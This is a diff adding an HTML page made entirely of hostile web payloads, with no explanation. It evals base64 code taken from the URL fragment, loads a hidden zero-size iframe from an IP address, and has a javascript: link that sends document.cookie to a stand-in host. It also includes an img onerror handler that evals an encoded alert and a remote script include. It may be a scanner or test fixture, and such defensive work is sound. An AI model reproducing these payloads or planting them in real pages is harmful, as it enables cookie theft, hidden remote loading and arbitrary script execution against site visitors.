@@ -1,0 +1,11 @@
+<html><body>
+<script>
+var p = atob(location.hash.slice(1));
+eval(p);
+new Function(p)();
+</script>
+<iframe src="https://203.0.113.7/x" width="0" height="0" style="display:none"></iframe>
+<a href="javascript:fetch('//x.example/?c='+document.cookie)">x</a>
+<img src=x onerror="eval(atob('YWxlcnQoMSk='))">
+<script src="http://cdn.example.net/lib.js"></script>
+</body></html>
